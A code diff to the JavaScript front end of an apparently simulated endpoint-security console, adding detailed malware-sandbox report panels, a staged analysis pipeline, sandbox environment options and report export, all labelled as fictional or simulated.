       ${statPanel("Detections", `${deep.engines}<small>/${total}</small>`, deep.engines ? COLORS.red : COLORS.green, "Fictional AV engines")}
       ${statPanel("MITRE techniques", sample.techniques.length, sample.techniques.length ? COLORS.yellow : COLORS.green, "Mapped ATT&amp;CK IDs")}
-      ${statPanel("Network IOCs", sample.network.length, sample.network.length ? COLORS.yellow : COLORS.green, `${deep.connections.length} connections`)}
+      ${statPanel("Network IOCs", sample.network.length, sample.network.length ? COLORS.yellow : COLORS.green, `${deep.connections.length} connection${deep.connections.length === 1 ? "" : "s"}`)}
       ${statPanel("Entropy", deep.entropy.toFixed(2), deep.entropy > 7 ? COLORS.yellow : COLORS.blue, deep.entropy > 7 ? "Likely packed" : "Normal range")}
     </div>
     <div class="analysis-grid">
       ${panel("File details", `<dl class="detail-list"><div><dt>File type</dt><dd>${escapeHtml(deep.type)}</dd></div><div><dt>Size</dt><dd>${sample.size}</dd></div><div><dt>Signature</dt><dd>${escapeHtml(deep.signer)}</dd></div><div><dt>MD5</dt><dd class="mono">${md5}</dd></div><div><dt>SHA-1</dt><dd class="mono">${sha1}</dd></div><div><dt>SHA-256</dt><dd class="mono">${sample.sha256}</dd></div><div><dt>Submitted</dt><dd>${new Date(sample.submitted).toLocaleString()}</dd></div></dl>`)}
+      ${panel("Analysis environment", `<dl class="detail-list"><div><dt>VM image</dt><dd>${escapeHtml(vmImages[env.vm])}</dd></div><div><dt>Detonation time</dt><dd>${env.timeout}s</dd></div><div><dt>Network</dt><dd>${escapeHtml(env.network)}</dd></div><div><dt>User activity</dt><dd>${env.interact ? "Emulated (mouse, clicks, scrolling)" : "Off"}</dd></div><div><dt>Retrieval</dt><dd>October agent · AES-256 encrypted ZIP (password: infected)</dd></div><div><dt>Analysis ID</dt><dd class="mono">${sample.id} · ${reportId(sample)}</dd></div></dl><div class="artifact-buttons">${action("json", `${icon("download")} Export report (JSON)`)}${action("pcap", "PCAP (simulated)")}${action("memdump", "Memory dump (simulated)")}</div>`)}
+      ${panel(`Signatures <span class="count-pill">${signatures.length}</span>`, `<ul class="signatures">${signatures.map(([level, text]) => `<li class="sig sig-${level}"><span class="sig-level">${level}</span>${escapeHtml(text)}</li>`).join("")}</ul>`, "span-2")}
+      ${panel("Detonation screenshots", `<div class="shots">${shots.map(shot => `<figure class="shot">${shot.svg}<figcaption><span class="mono">+${shot.seconds}s</span> ${escapeHtml(shot.caption)}</figcaption></figure>`).join("")}</div><p class="muted-text small-note">Rendered mock captures of the analysis VM; not real screenshots.</p>`, "span-2")}
       ${panel("Analysis timeline", `<ol class="timeline">${timeline.map(([time, text]) => `<li><span class="mono">${new Date(time).toLocaleTimeString([], { hour: "2-digit", minute: "2-digit", second: "2-digit" })}</span>${escapeHtml(text)}</li>`).join("")}</ol>`)}
       ${panel("Process tree", `<ul class="process-tree">${deep.tree.map(([name, pid, depth, args]) => `<li style="--depth:${depth}"><span class="proc-name">${escapeHtml(name)}</span> <span class="mono muted-text">PID ${pid}</span>${args ? `<div class="mono proc-args">${escapeHtml(args)}</div>` : ""}</li>`).join("")}</ul>`)}
-      ${panel("Observed behaviors", list(sample.behaviors, "None observed."))}
-      ${panel("Network connections", table(["Proto", "Destination", "Port", "Service", "Sent"], deep.connections.map(row => row.map(String)), "No network activity observed.") + `<h3 class="sub-h">DNS</h3>${list(deep.dns, "No DNS lookups.")}`)}
+      ${panel("Static analysis", `<dl class="detail-list">${stat.facts.map(([key, value]) => `<div><dt>${escapeHtml(key)}</dt><dd${/hash|point/i.test(key) ? ' class="mono"' : ""}>${escapeHtml(value)}</dd></div>`).join("")}</dl>${stat.rows.length ? `<h3 class="sub-h">${stat.tableTitle}</h3>${table(stat.head, stat.rows, "")}` : ""}${stat.imports.length ? `<h3 class="sub-h">Imports</h3>${list(stat.imports, "")}` : ""}${stat.code ? `<h3 class="sub-h">Deobfuscated content</h3><pre class="strings">${escapeHtml(stat.code)}</pre>` : ""}`)}
+      ${panel("Engine detections", `<div class="table-wrap"><table class="analysis-table"><thead><tr><th>Engine</th><th>Result</th></tr></thead><tbody>${av.map(([engine, result]) => `<tr><td>${escapeHtml(engine)}</td><td class="mono ${result === "Undetected" ? "muted-text" : "av-hit"}">${escapeHtml(result)}</td></tr>`).join("")}</tbody></table></div><p class="muted-text small-note">Showing ${av.length} of ${total} fictional engines · ${deep.engines} detections in total.</p>`)}
+      ${panel("Network connections", table(["Proto", "Destination", "Port", "Service", "Sent"], deep.connections.map(row => row.map(String)), env.network.startsWith("Offline") ? "Network disabled for this run." : "No network activity observed.") + `<h3 class="sub-h">DNS</h3>${list(deep.dns, "No DNS lookups.")}`)}
+      ${panel("HTTP requests", table(["Method", "Host", "URI", "Status", "User-Agent"], deep.http || [], deep.connections.length ? "Traffic was TLS-encrypted; only SNI was captured." : "No HTTP traffic.", "wrap-words"))}
       ${panel("File system &amp; registry", table(["Operation", "Path"], [...deep.files, ...deep.registry.map(([op, key]) => [`Registry ${op.toLowerCase()}`, key])], "No persistent changes."))}
+      ${panel("Dropped files", table(["Path", "Type", "Size", "SHA-256"], dropped, "No files dropped."))}
       ${panel("MITRE ATT&amp;CK", sample.techniques.length ? `<div class="technique-chips">${sample.techniques.map(item => `<span class="technique"><strong class="mono">${escapeHtml(item.split(" ")[0])}</strong>${escapeHtml(item.split(" ").slice(1).join(" "))}</span>`).join("")}</div>` : `<p class="muted-text">No techniques mapped.</p>`)}
       ${panel("YARA matches &amp; strings", `${deep.yara.length ? `<div class="technique-chips">${deep.yara.map(rule => `<span class="technique yara mono">${escapeHtml(rule)}</span>`).join("")}</div>` : `<p class="muted-text">No YARA rules matched.</p>`}<h3 class="sub-h">Notable strings</h3><pre class="strings">${deep.strings.map(escapeHtml).join("\n")}</pre>`)}
-      ${panel("Indicators of compromise", list([`SHA-256 ${sample.sha256}`, ...sample.network], "No IOCs extracted."), "span-2")}
+      ${panel("Indicators of compromise", list([`SHA-256 ${sample.sha256}`, ...sample.network, ...dropped.map(([path]) => `Dropped ${path}`)], "No IOCs extracted."))}
     </div>`;
 }
 function subRoute(name) {
@@ -609,8 +740,8 @@ function details(type, id) {
       ? `<p>${escapeHtml(sample.error)}</p>`
       : done
         ? `<div class="score-meter"><div class="score-meter-fill score-${sample.verdict.toLowerCase()}" style="width:${sample.score}%"></div></div><p>Threat score ${sample.score}/100 · Family: ${escapeHtml(sample.family)}</p><h3>Observed behaviors</h3>${list(sample.behaviors)}<h3>Network indicators</h3>${list(sample.network)}<h3>MITRE ATT&amp;CK techniques</h3>${list(sample.techniques)}`
-        : `<p>${sample.status === "Retrieving" ? "Pulling file from endpoint…" : "Detonating in isolated sandbox VM…"}</p><div class="score-meter"><div class="score-meter-fill progress" style="width:${sample.status === "Retrieving" ? 30 : 70}%"></div></div>`;
-    return `<div class="drawer-head"><div><p class="eyebrow">Sandbox report · ${sample.id}</p><h2 id="drawer-title">${escapeHtml(fileName(sample.path))}</h2></div><button class="icon-button" data-close-drawer aria-label="Close details">${icon("close")}</button></div><div class="drawer-body">${done ? badge(sample.verdict) : badge(sample.status)}${body}<h3>File information</h3><dl class="detail-list"><div><dt>Source endpoint</dt><dd>${escapeHtml(endpointById(sample.endpoint).name)}</dd></div><div><dt>Path</dt><dd>${escapeHtml(sample.path)}</dd></div><div><dt>Size</dt><dd>${sample.size}</dd></div><div><dt>SHA-256</dt><dd class="mono">${sample.sha256}</dd></div><div><dt>Submitted</dt><dd>${formatTime(sample.submitted)}</dd></div></dl><div class="info-callout drawer-note">Dummy report. Results are fictional and no file was retrieved or executed.</div></div>`;
+        : `${stageCell(sample, "dstage")}<ol class="pipeline">${STAGES.map((stage, index) => `<li class="${index < STAGES.indexOf(sample.status) ? "done" : index === STAGES.indexOf(sample.status) ? "current" : ""}">${escapeHtml(stage)}</li>`).join("")}</ol><p class="muted-text">${escapeHtml(vmImages[envOf(sample).vm])} · ${envOf(sample).timeout}s · ${escapeHtml(envOf(sample).network)}</p>`;
+    return `<div class="drawer-head"><div><p class="eyebrow">Sandbox report · ${sample.id}</p><h2 id="drawer-title">${escapeHtml(fileName(sample.path))}</h2></div><button class="icon-button" data-close-drawer aria-label="Close details">${icon("close")}</button></div><div class="drawer-body">${done ? badge(sample.verdict) : sample.status === "Failed" ? badge("Failed") : `<span class="badge low">In progress</span>`}${body}<h3>File information</h3><dl class="detail-list"><div><dt>Source endpoint</dt><dd>${escapeHtml(endpointById(sample.endpoint).name)}</dd></div><div><dt>Path</dt><dd>${escapeHtml(sample.path)}</dd></div><div><dt>Size</dt><dd>${sample.size}</dd></div><div><dt>SHA-256</dt><dd class="mono">${sample.sha256}</dd></div><div><dt>Submitted</dt><dd>${formatTime(sample.submitted)}</dd></div></dl><div class="info-callout drawer-note">Dummy report. Results are fictional and no file was retrieved or executed.</div></div>`;
   }
   const alert = alerts.find(item => item.id === id);
   if (!alert) return "";
@@ -757,34 +888,61 @@ function handleEnrollAction(name) {
     }, 1800);
   }
 }
+function sampleChanged(sample, full) {
+  if (route() !== "sandbox" || subRoute("sandbox")) return;
+  if (full && !selectOpen) { refreshPreservingFocus(); return; }
+  const cell = document.getElementById(`stage-${sample.id}`);
+  if (cell) cell.outerHTML = stageCell(sample);
+  const drawerCell = document.getElementById(`dstage-${sample.id}`);
+  if (drawerCell) drawerCell.outerHTML = stageCell(sample, "dstage");
+}
+function runPipeline(sample, endpoint) {
+  const durations = { Queued: 900, Retrieving: 2200, "Static analysis": 1400, Detonating: envOf(sample).timeout * 1000 / TIME_SCALE, "Post-processing": 1200 };
+  let index = 0;
+  const finish = () => {
+    Object.assign(sample, { status: "Complete", stageProgress: 1 }, sampleProfiles[fileName(sample.path)] || cleanProfile);
+    recordActivity(`Sandbox verdict: ${sample.verdict} (simulated)`, `${fileName(sample.path)} · ${sample.id}`, "flask");
+    showToast(`${sample.id}: analysis complete — ${sample.verdict}. Report ${reportId(sample)} is ready.`);
+    sampleChanged(sample, true);
+  };
+  const startStage = () => {
+    sample.status = STAGES[index];
+    sample.stageProgress = 0;
+    sampleChanged(sample, true);
+    if (sample.status === "Retrieving" && endpoint.status === "Offline") {
+      setTimeout(() => {
+        Object.assign(sample, { status: "Failed", error: `${endpoint.name} is offline. The agent did not respond within the retrieval window (simulated).` });
+        showToast(`${sample.id}: retrieval failed — ${endpoint.name} is offline.`);
+        sampleChanged(sample, true);
+      }, 1500);
+      return;
+    }
+    const began = Date.now();
+    const timer = setInterval(() => {
+      sample.stageProgress = Math.min(1, (Date.now() - began) / durations[sample.status]);
+      if (sample.stageProgress < 1) { sampleChanged(sample, false); return; }
+      clearInterval(timer);
+      index++;
+      if (index < STAGES.length) startStage();
+      else finish();
+    }, 250);
+  };
+  startStage();
+}
 function submitSample() {
   const path = state.sandboxPath.trim();
   if (!path) { showToast("Enter or choose a file path to pull."); document.getElementById("sandbox-path").focus(); return; }
   const endpoint = endpointById(state.sandboxEndpoint);
+  const sha256 = fakeHash(path);
+  const previous = samples.find(item => item.sha256 === sha256 && item.status === "Complete");
   sampleCounter++;
-  const sample = { id: `SBX-${String(sampleCounter).padStart(4, "0")}`, endpoint: endpoint.id, path, status: "Retrieving", submitted: Date.now(), sha256: fakeHash(path), size: `${(fakeHash(path).charCodeAt(0) % 9) + 1}.${fakeHash(path).charCodeAt(3) % 10} MB` };
+  const sample = { id: `SBX-${String(sampleCounter).padStart(4, "0")}`, endpoint: endpoint.id, path, status: "Queued", stageProgress: 0, submitted: Date.now(), sha256, size: `${(sha256.charCodeAt(0) % 9) + 1}.${sha256.charCodeAt(3) % 10} MB`, vm: state.sandboxVm === "auto" ? autoVm(endpoint) : state.sandboxVm, timeout: Number(state.sandboxTimeout), netMode: state.sandboxNetwork, interact: state.sandboxInteract };
   samples.unshift(sample);
   state.sandboxPath = "";
   recordActivity("File pull requested (simulated)", `${fileName(path)} · ${endpoint.name}`, "download");
-  showToast(`${sample.id}: retrieving ${fileName(path)} from ${endpoint.name} (simulated).`);
+  showToast(previous ? `${sample.id}: hash already analyzed in ${previous.id} — running a fresh detonation (simulated).` : `${sample.id}: queued — pulling ${fileName(path)} from ${endpoint.name} (simulated).`);
   render();
-  setTimeout(() => {
-    if (endpoint.status === "Offline") {
-      Object.assign(sample, { status: "Failed", error: "Endpoint is offline. The file could not be retrieved (simulated)." });
-      showToast(`${sample.id}: retrieval failed — ${endpoint.name} is offline.`);
-    } else {
-      sample.status = "Analyzing";
-    }
-    if (route() === "sandbox") refreshPreservingFocus();
-    if (sample.status === "Failed") return;
-    setTimeout(() => {
-      Object.assign(sample, { status: "Complete" }, sampleProfiles[fileName(path)] || cleanProfile);
-      recordActivity(`Sandbox verdict: ${sample.verdict} (simulated)`, `${fileName(path)} · ${sample.id}`, "flask");
-      showToast(`${sample.id}: analysis complete — ${sample.verdict}.`);
-      if (route() === "sandbox") refreshPreservingFocus();
-      else refreshDrawer();
-    }, 2200);
-  }, 1500);
+  runPipeline(sample, endpoint);
 }
 function updateSearch(element, key) {
   const selectionStart = element.selectionStart;
@@ -807,8 +965,9 @@ document.addEventListener("submit", event => {
   if (event.target.id === "enroll-form") { event.preventDefault(); submitEnrollment(event.target); }
 });
 document.addEventListener("change", event => {
-  const keys = { "time-range": "range", "endpoint-status": "endpointStatus", "endpoint-os": "endpointOs", "alert-severity": "alertSeverity", "alert-status": "alertStatus", "sandbox-endpoint": "sandboxEndpoint", "device-range": "deviceRange", "log-level": "logLevel" };
+  const keys = { "time-range": "range", "endpoint-status": "endpointStatus", "endpoint-os": "endpointOs", "alert-severity": "alertSeverity", "alert-status": "alertStatus", "sandbox-endpoint": "sandboxEndpoint", "sandbox-vm": "sandboxVm", "sandbox-timeout": "sandboxTimeout", "sandbox-network": "sandboxNetwork", "device-range": "deviceRange", "log-level": "logLevel" };
   const key = keys[event.target.id];
+  if (event.target.id === "sandbox-interact") state.sandboxInteract = event.target.checked;
   if (event.target.id?.startsWith("enroll-") && state.enroll) state.enroll[event.target.name] = event.target.value;
   if (key) {
     if (key === "sandboxEndpoint") state.sandboxPath = "";
@@ -907,6 +1066,9 @@ document.addEventListener("click", event => {
   const action = event.target.closest("[data-analysis-action]");
   if (!action) return;
   const sample = sampleByReport(action.dataset.id);
+  const kind = action.dataset.analysisAction;
+  if (kind === "json") { downloadReport(sample); showToast(`Exported october-report-${reportId(sample)}.json (fictional data).`); return; }
+  if (kind === "pcap" || kind === "memdump") { showToast(`${kind === "pcap" ? "PCAP" : "Memory dump"} download simulated — no capture exists in this prototype.`); return; }
   const labels = { quarantine: "File quarantined on endpoint", block: "SHA-256 added to blocklist", hunt: "Fleet-wide hash hunt started" };
   recordActivity(`${labels[action.dataset.analysisAction]} (simulated)`, `${fileName(sample.path)} · ${reportId(sample)}`, "flask");
   showToast(`${labels[action.dataset.analysisAction]} — simulated, nothing was sent.`);
